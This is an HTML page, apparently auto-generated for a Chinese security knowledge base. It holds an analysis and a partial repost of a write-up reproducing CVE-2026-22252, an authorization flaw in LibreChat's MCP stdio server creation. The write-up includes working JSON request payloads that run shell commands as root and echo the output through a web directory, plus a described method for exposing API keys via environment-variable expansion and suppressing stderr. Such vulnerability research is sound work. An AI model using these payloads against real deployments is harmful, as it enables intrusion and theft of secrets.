@@ -1,0 +1,314 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>LibreChat授权漏洞(CVE-2026-22252)分析与复现 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>LibreChat授权漏洞(CVE-2026-22252)分析与复现</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-15
+ · 作者：1174735059082055 · <a href="https://xz.aliyun.com/news/91222" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击、AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+LibreChat是一个开源、免费、高度可定制的统一AI对话平台，可在单一界面中聚合并运行来自任意厂商的大模型，并支持通过MCP（Model Context Protocol，模型上下文协议）为AI Agent挂载本地工具（Tools）与数据源。CVE-2026-22252是LibreChat v0.8.2-rc2之前版本存在的授权问题漏洞：MCP stdio传输方式接受任意命令且未经验证，导致任何经过身份验证的普通用户可通过单个API请求以root身份在容器内执行任意shell命令，属于典型的AI平台/AI Agent工具链（MCP生态）安全漏洞。
+
+时间线：
+- 漏洞影响范围：LibreChat &lt; v0.8.2-rc2（复现环境使用0.8.2-rc1版本）
+- 修复版本：v0.8.2-rc2
+- 文章发布日期：2026-01-15
+
+攻击原理：
+1. 权限模型缺陷：packages/data-provider/src/permissions.ts中mcpServersPermissionsSchema默认赋予所有注册用户对MCP_SERVERS的USE（使用）和CREATE（创建）权限（无分享权限），攻击者只需注册普通账号即可创建mcpserver。
+2. 输入校验缺失：MCPServerUserInputSchema中StdioOptionsSchema的command字段直接接收任意字符串作为可执行程序，无白名单或路径清洗；args作为命令参数数组直接传递；env字段经extractEnvVariable主动解析&#34;${VAR_NAME}&#34;形式的环境变量引用，可被用于窃取服务器敏感变量（如OPENAI_API_KEY）；stderr字段可抑制错误输出。
+3. 命令执行链路：攻击者通过api/mcp/servers路由调用createMCPServerController创建恶意mcpserver后，还需连接使用才会触发执行——packages/api/src/mcp/connection.ts走stdio分支，实例化StdioClientTransport对象并调用其start方法，最终在容器内以root身份执行command指定的命令。
+
+攻击详情：
+1. 注册任意默认权限账号并登录获取token；
+2. 向api/mcp/servers提交恶意配置：type设为&#34;stdio&#34;，command设为&#34;/bin/sh&#34;，args设为[&#34;-c&#34;, &#34;id &gt; /tmp/111.txt&#34;]，成功实现命令执行；
+3. 通过将输出重定向到Web资源目录（如/app/client/public/images/output.txt）实现命令执行结果回显；
+4. 可进一步利用env字段的transform逻辑构造&#34;${OPENAI_API_KEY}&#34;等payload，服务器在执行前自动将其替换为真实值，攻击者通过读取命令输出即可窃取密钥。
+
+攻击特征：
+- 低门槛高危害：仅需一个默认权限的认证用户，通过单个API请求即可获得容器内root权限的任意命令执行；
+- 权限提升显著：从普通认证用户直接跃升至root身份执行系统命令；
+- 具备防御规避能力：可设置stderr选项抑制恶意命令报错，避免在服务器后台日志中留下明显错误堆栈，降低被管理员发现的风险；
+- 数据窃取风险：env变量主动解析机制可被滥用于窃取API密钥等敏感环境变量；
+- 修复措施：v0.8.2-rc2在API层面对type: &#34;stdio&#34;请求返回400 Bad Request，并在MCPServerUserInputSchema中移除omitServerManagedFields(StdioOptionsSchema)，将stdio类型从API允许的输入白名单中剔除，从根源阻断通过HTTP接口配置本地进程的路径；但通过yaml文件配置stdio类型mcpserver的路径仍然保留，存在残余攻击面。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:27:14</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">LibreChat 授权问题漏洞(CVE-2026-22252)
+漏洞描述
+LibreChat是LibreChat开源的一个免费、高度可定制的统一 AI 对话平台，能够在一个界面中聚合并运行来自任意厂商的大模型。
+LibreChat v0.8.2-rc2之前版本存在授权问题漏洞，该漏洞源于MCP stdio传输接受任意命令且未经验证，可能导致任何经过身份验证的用户通过单个API请求以root身份在容器内执行shell命令。
+环境搭建
+根据漏洞描述选择合适的软件版本，我这里用的是：0.8.2-rc1。然后需要注意的是在执行
+docker compose up -d
+之前还要修改一下 docker-compose.yml 文件，注释掉最新版的镜像，利用本地文件进行构建，
+访问
+http://localhost:3080/login
+如下，
+漏洞代码分析
+先定位到
+packages/data-provider/src/permissions.ts
+文件，这个文件是用于定义和验证用户权限的，其中 Permissions 定义了用户可以对资源做什么，比如
+USE
+(使用),
+CREATE
+(创建),
+UPDATE
+(更新) 等，
+我们重点关注
+mcpServersPermissionsSchema
+对象，这个对象是定义了默认用户对
+MCP_SERVERS
+的使用权限：默认用户具有其使用和创建权限，没有分享权限。
+意思是我们注册的默认用户可以创建一个新的 mcpserver。
+接着我们看看创建一个新的 mcpserver 的逻辑，攻击者可以通过访问
+api/mcp/servers
+路由进行创建
+跟进这个
+createMCPServerController
+方法
+看到会把我们的创建参数传给
+MCPServerUserInputSchema.safeParse
+方法解析，具体是什么参数呢？
+跟进
+MCPServerUserInputSchema
+，注意到有四种不同的连接传输方式，我们主要关注 stdio 类型的连接方式，
+StdioOptionsSchema 对象及参数定义：
+export const StdioOptionsSchema = BaseOptionsSchema.extend({
+  // 攻击者必须将此字段设为 &#39;stdio&#39;，才能让后端进入那个没有任何过滤的 StdioClientTransport 逻辑分支。
+  type: z.literal(&#39;stdio&#39;).optional(),
+  // 没有任何校验（如白名单或路径清洗），直接接收字符串作为可执行程序。
+  // 攻击者将其设为 &#34;/bin/sh&#34; 或 &#34;cmd.exe&#34; 即可获得 Shell 执行权限。
+  command: z.string(),
+  // 传递给上述命令的参数数组。
+  // 攻击者在此传递恶意 Payload，例如 [&#34;-c&#34;, &#34;id &gt; /tmp/hacked&#34;]。
+  args: z.array(z.string()),
+  // 允许设置子进程的环境变量。
+  // 这里的 transform 逻辑非常危险：它会调用 extractEnvVariable 解析 &#34;${VAR_NAME}&#34;。
+  // 攻击者可以构造 Payload 引用服务器敏感变量（如 &#34;${OPENAI_API_KEY}&#34;），
+  // 服务器会在执行前自动将其替换为真实值，攻击者通过读取命令输出即可窃取密钥。
+  env: z
+    .record(z.string(), z.string())
+    .optional()
+    .transform((env) =&gt; {
+      if (!env) {
+        return env;
+      }
+
+      const processedEnv: Record&lt;string, string&gt; = {};
+      for (const [key, value] of Object.entries(env)) {
+        // 关键点：这里的主动解析导致了环境变量泄露漏洞
+        processedEnv[key] = extractEnvVariable(value);
+      }
+      return processedEnv;
+    }),
+
+  // 控制错误输出流。
+  // 攻击者可以利用它（例如设为忽略）来抑制恶意命令可能产生的报错信息，
+  // 避免在服务器后台日志中留下明显的错误堆栈，从而降低被管理员发现的风险。
+  stderr: z.any().optional(),
+});
+正常情况下这里的 command 和 args 是为了让用户（通常是管理员或开发者）
+挂载本地工具（Tools）和数据源
+给大模型使用的，比如：
+Command
+:
+uvx
+Args
+:
+[&#34;mcp-server-sqlite&#34;, &#34;--db-path&#34;, &#34;/data/my_data.db&#34;]
+Command
+:
+/usr/bin/python3
+Args
+:
+[&#34;/opt/scripts/weather.py&#34;]
+但是这里没用进行过滤就导致了攻击者可以填入任意命令，所以现在知道我们可以通过创建 stdio 连接方式的 mcpserver，并让参数 command 和 args 为我们的恶意命令来实现利用。
+但是这里只是创建还没法触发命令执行，还需要连接使用，来到
+packages/api/src/mcp/connection.ts
+，这里会走 stdio 分支
+然后 new 了个StdioClientTransport 对象，在其内部会调用到 start 方法，
+最后在这里面进行了命令执行。
+漏洞复现
+注册默认用户
+先随便注册一个账号
+登录获取 token
+创建恶意 mcpserver
+{
+    &#34;config&#34;: {
+      &#34;type&#34;: &#34;stdio&#34;,
+      &#34;title&#34;: &#34;test&#34;,
+      &#34;command&#34;: &#34;/bin/sh&#34;,
+      &#34;args&#34;: [&#34;-c&#34;, &#34;id &gt; /tmp/111.txt&#34;]
+    }
+  }
+查看服务器 tmp 目录，成功实现命令执行，
+加可以通过写资源文件目录实现回显
+{
+    &#34;config&#34;: {
+      &#34;type&#34;: &#34;stdio&#34;,
+      &#34;title&#34;: &#34;test&#34;,
+      &#34;command&#34;: &#34;/bin/sh&#34;,
+      &#34;args&#34;: [&#34;-c&#34;, &#34;id &gt; /app/client/public/images/output.txt&#34;]
+    }
+  }
+漏洞修复
+修复了两处文件，
+api/server/routes/__tests__/mcp.spec.js
+中修复后用户发送
+type: &#34;stdio&#34;
+，服务器返回
+400 Bad Request
+然后还修复了
+packages/data-provider/src/mcp.ts
+文件的 MCPServerUserInputSchema 对象，
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
